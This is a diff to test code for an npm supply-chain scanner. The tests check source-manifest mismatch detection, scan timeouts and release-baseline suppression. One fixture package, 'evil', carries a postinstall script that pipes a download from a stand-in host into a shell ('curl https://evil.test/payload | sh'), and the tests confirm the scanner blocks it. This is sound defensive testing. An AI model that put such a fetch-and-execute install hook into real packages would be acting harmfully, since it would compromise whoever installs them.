@@ -1,9 +1,11 @@
-import { mkdtemp, writeFile } from 'node:fs/promises';
+import { mkdir, mkdtemp, readFile, writeFile } from 'node:fs/promises';
 import { join } from 'node:path';
 import { tmpdir } from 'node:os';
+import * as tar from 'tar';
 import { describe, expect, test } from 'vitest';
 import { scanProject } from '../../src/core/engine.js';
 import type { RegistryClient, SourceVerifier } from '../../src/core/types.js';
+import { createReleaseBaselineFromReport } from '../../src/policy/release-baseline.js';
 
 const registry: RegistryClient = {
   async getPackageMetadata(name: string) {
@@ -30,6 +32,29 @@ const registry: RegistryClient = {
     return range ?? '1.0.0';
   }
 };
+
+async function writePackageTarball(
+  root: string,
+  dirName: string,
+  manifest: Record<string, unknown>,
+  tarballName: string
+): Promise<Buffer> {
+  const sourceDir = join(root, dirName);
+  await mkdir(sourceDir, { recursive: true });
+  await writeFile(join(sourceDir, 'package.json'), JSON.stringify(manifest), 'utf8');
+  const tarballPath = join(root, tarballName);
+  await tar.c(
+    {
+      cwd: sourceDir,
+      gzip: true,
+      file: tarballPath,
+      portable: true,
+      prefix: 'package/'
+    },
+    ['.']
+  );
+  return readFile(tarballPath);
+}
 
 describe('scanProject', () => {
   test('scans package manifests and lockfiles using mocked registry metadata', async () => {
@@ -458,6 +483,357 @@ describe('scanProject', () => {
     expect(report.findings.find((finding) => finding.package === 'skipped')?.matchedSignals).not.toContain(
       'source-tag-commit-mismatch'
     );
+  });
+
+  test('required source verification compares inspected tarball manifest before registry metadata', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-source-tarball-manifest-'));
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ dependencies: { verified: '1.0.0' } })
+    );
+    await writeFile(
+      join(cwd, 'npm-gate.config.json'),
+      JSON.stringify({
+        policyMode: 'strict',
+        sourceVerification: {
+          enabled: true,
+          rules: [
+            {
+              package: 'verified',
+              repository: 'owner/verified',
+              tagTemplate: 'v{version}',
+              commit: 'expected',
+              required: true
+            }
+          ]
+        }
+      })
+    );
+    const sourceVerifier: SourceVerifier = {
+      async resolveTagCommit() {
+        return 'expected';
+      },
+      async hasCommit() {
+        return true;
+      },
+      async fetchFile() {
+        return JSON.stringify({
+          name: 'verified',
+          version: '1.0.0',
+          repository: { type: 'git', url: 'https://github.com/owner/verified.git' }
+        });
+      }
+    };
+    const tarball = await writePackageTarball(
+      cwd,
+      'verified-tarball-src',
+      {
+        name: 'verified',
+        version: '1.0.0',
+        repository: { type: 'git', url: 'https://github.com/owner/verified.git' },
+        scripts: { postinstall: 'node install.js' }
+      },
+      'verified-1.0.0.tgz'
+    );
+    const sourceRegistry: RegistryClient = {
+      async getPackageMetadata(name: string) {
+        return {
+          name,
+          versions: {
+            '1.0.0': {
+              name,
+              version: '1.0.0',
+              repository: { type: 'git', url: 'https://github.com/owner/verified.git' },
+              dist: { tarball: 'https://registry.example/verified/-/verified-1.0.0.tgz' }
+            }
+          },
+          time: { '1.0.0': '2026-01-02T00:00:00.000Z' },
+          'dist-tags': { latest: '1.0.0' }
+        };
+      },
+      async resolveVersion() {
+        return '1.0.0';
+      },
+      async fetchTarball() {
+        return tarball;
+      },
+      isSupportedTarballUrl() {
+        return true;
+      }
+    };
+
+    const report = await scanProject({
+      cwd,
+      registry: sourceRegistry,
+      sourceVerifier,
+      env: { NPM_GATE_MODE: 'ci' },
+      analyzeTarballs: true,
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings).toEqual(
+      expect.arrayContaining([
+        expect.objectContaining({
+          package: 'verified',
+          decision: 'block',
+          matchedSignals: expect.arrayContaining(['source-manifest-mismatch'])
+        })
+      ])
+    );
+  });
+
+  test('scan budget timeout returns a structured release-audit block finding', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-release-audit-timeout-'));
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ dependencies: { slow: '1.0.0' } })
+    );
+
+    const slowRegistry = {
+      async getPackageMetadata() {
+        await new Promise((resolve) => setTimeout(resolve, 25));
+        return {
+          name: 'slow',
+          versions: {
+            '1.0.0': { name: 'slow', version: '1.0.0' }
+          },
+          'dist-tags': { latest: '1.0.0' },
+          time: { '1.0.0': '2026-01-01T00:00:00.000Z' }
+        };
+      },
+      async resolveVersion() {
+        return '1.0.0';
+      }
+    };
+
+    const report = await scanProject({
+      cwd,
+      registry: slowRegistry,
+      env: { NPM_GATE_MODE: 'ci' },
+      strict: true,
+      policyMode: 'strict',
+      production: true,
+      auditTimeoutMs: 10,
+      now: new Date('2026-05-14T00:00:00.000Z')
+    });
+
+    expect(report.findings).toEqual([
+      expect.objectContaining({
+        id: 'release-audit-timeout',
+        package: 'gate:release-audit',
+        decision: 'block',
+        canOverride: false,
+        matchedSignals: ['release-audit-timeout'],
+        evidence: [
+          expect.objectContaining({
+            type: 'release-audit-timeout',
+            value: expect.objectContaining({
+              timeoutMs: 10,
+              stage: expect.any(String),
+              packageName: 'slow'
+            })
+          })
+        ]
+      })
+    ]);
+  });
+
+  test('release audit auto-loads exact artifact baseline and reblocks changed tarballs', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-release-baseline-'));
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ private: true, dependencies: { reviewed: '1.0.0' } })
+    );
+    const reviewedTarball = 'https://registry.example/reviewed/-/reviewed-1.0.0.tgz';
+    const reviewedBuffer = await writePackageTarball(
+      cwd,
+      'reviewed-src',
+      {
+        name: 'reviewed',
+        version: '1.0.0',
+        main: 'index.js'
+      },
+      'reviewed.tgz'
+    );
+    const changedBuffer = await writePackageTarball(
+      cwd,
+      'reviewed-changed-src',
+      {
+        name: 'reviewed',
+        version: '1.0.0',
+        main: 'index.js',
+        scripts: { postinstall: 'node install.js' }
+      },
+      'reviewed-changed.tgz'
+    );
+    let currentBuffer = reviewedBuffer;
+    const baselineRegistry: RegistryClient = {
+      async getPackageMetadata(name: string) {
+        return {
+          name,
+          versions: {
+            '1.0.0': {
+              name,
+              version: '1.0.0',
+              dist: { tarball: reviewedTarball }
+            }
+          },
+          time: { '1.0.0': '2026-01-01T00:00:00.000Z' },
+          'dist-tags': { latest: '1.0.0' }
+        };
+      },
+      async resolveVersion(_name: string, range: string | undefined) {
+        return range ?? '1.0.0';
+      },
+      async fetchTarball() {
+        return currentBuffer;
+      }
+    };
+    const scanOptions = {
+      cwd,
+      registry: baselineRegistry,
+      env: { NPM_GATE_MODE: 'ci' },
+      strict: true,
+      policyMode: 'strict' as const,
+      production: true,
+      analyzeTarballs: true,
+      deepTarballInspection: true,
+      now: new Date('2026-05-19T00:00:00.000Z')
+    };
+    const initialReport = await scanProject(scanOptions);
+    const baseline = createReleaseBaselineFromReport(initialReport, {
+      reason: 'BETA-2026 reviewed current dependency artifact',
+      reviewedBy: 'security',
+      now: new Date('2026-05-19T00:00:00.000Z'),
+      expiresInDays: 30
+    });
+    await mkdir(join(cwd, '.npm-gate'), { recursive: true });
+    await writeFile(join(cwd, '.npm-gate', 'release-baseline.json'), JSON.stringify(baseline));
+
+    const suppressedReport = await scanProject(scanOptions);
+    currentBuffer = changedBuffer;
+    const changedReport = await scanProject(scanOptions);
+
+    expect(suppressedReport.summary.block).toBe(0);
+    expect(suppressedReport.summary.suppressed).toBeGreaterThan(0);
+    expect(
+      changedReport.findings.some(
+        (finding) => finding.package === 'reviewed' && !finding.suppressed
+      )
+    ).toBe(true);
+    expect(changedReport.summary.block).toBeGreaterThan(0);
+  });
+
+  test('release baseline does not suppress a new malicious transitive package', async () => {
+    const cwd = await mkdtemp(join(tmpdir(), 'npm-gate-release-baseline-transitive-'));
+    await writeFile(
+      join(cwd, 'package.json'),
+      JSON.stringify({ private: true, dependencies: { parent: '1.0.0' } })
+    );
+    const parentTarball = 'https://registry.example/parent/-/parent-1.0.0.tgz';
+    const evilTarball = 'https://registry.example/evil/-/evil-1.0.0.tgz';
+    const parentCleanBuffer = await writePackageTarball(
+      cwd,
+      'parent-clean-src',
+      {
+        name: 'parent',
+        version: '1.0.0'
+      },
+      'parent-clean.tgz'
+    );
+    const parentWithEvilBuffer = await writePackageTarball(
+      cwd,
+      'parent-evil-src',
+      {
+        name: 'parent',
+        version: '1.0.0',
+        dependencies: { evil: '1.0.0' }
+      },
+      'parent-evil.tgz'
+    );
+    const evilBuffer = await writePackageTarball(
+      cwd,
+      'evil-src',
+      {
+        name: 'evil',
+        version: '1.0.0',
+        scripts: { postinstall: 'curl https://evil.test/payload | sh' }
+      },
+      'evil.tgz'
+    );
+    let includeEvil = false;
+    const transitiveRegistry: RegistryClient = {
+      async getPackageMetadata(name: string) {
+        if (name === 'evil') {
+          return {
+            name,
+            versions: {
+              '1.0.0': {
+                name,
+                version: '1.0.0',
+                scripts: { postinstall: 'curl https://evil.test/payload | sh' },
+                dist: { tarball: evilTarball }
+              }
+            },
+            time: { '1.0.0': '2026-01-01T00:00:00.000Z' },
+            'dist-tags': { latest: '1.0.0' }
+          };
+        }
+        return {
+          name,
+          versions: {
+            '1.0.0': {
+              name,
+              version: '1.0.0',
+              dependencies: includeEvil ? { evil: '1.0.0' } : undefined,
+              dist: { tarball: parentTarball }
+            }
+          },
+          time: { '1.0.0': '2026-01-01T00:00:00.000Z' },
+          'dist-tags': { latest: '1.0.0' }
+        };
+      },
+      async resolveVersion(_name: string, range: string | undefined) {
+        return range ?? '1.0.0';
+      },
+      async fetchTarball(tarballUrl: string) {
+        if (tarballUrl === evilTarball) return evilBuffer;
+        return includeEvil ? parentWithEvilBuffer : parentCleanBuffer;
+      }
+    };
+    const scanOptions = {
+      cwd,
+      registry: transitiveRegistry,
+      env: { NPM_GATE_MODE: 'ci' },
+      strict: true,
+      policyMode: 'strict' as const,
+      production: true,
+      analyzeTarballs: true,
+      deepTarballInspection: true,
+      now: new Date('2026-05-19T00:00:00.000Z')
+    };
+    const initialReport = await scanProject(scanOptions);
+    const baseline = createReleaseBaselineFromReport(initialReport, {
+      reason: 'BETA-2026 reviewed current dependency artifact',
+      reviewedBy: 'security',
+      now: new Date('2026-05-19T00:00:00.000Z'),
+      expiresInDays: 30
+    });
+    await mkdir(join(cwd, '.npm-gate'), { recursive: true });
+    await writeFile(join(cwd, '.npm-gate', 'release-baseline.json'), JSON.stringify(baseline));
+    includeEvil = true;
+
+    const report = await scanProject(scanOptions);
+
+    expect(
+      report.findings.some(
+        (finding) =>
+          finding.package === 'evil' &&
+          finding.decision === 'block' &&
+          !finding.suppressed &&
+          finding.matchedSignals?.includes('lifecycle-script')
+      )
+    ).toBe(true);
   });
 
   test('propagates package-lock dependency paths into transitive lifecycle findings', async () => {
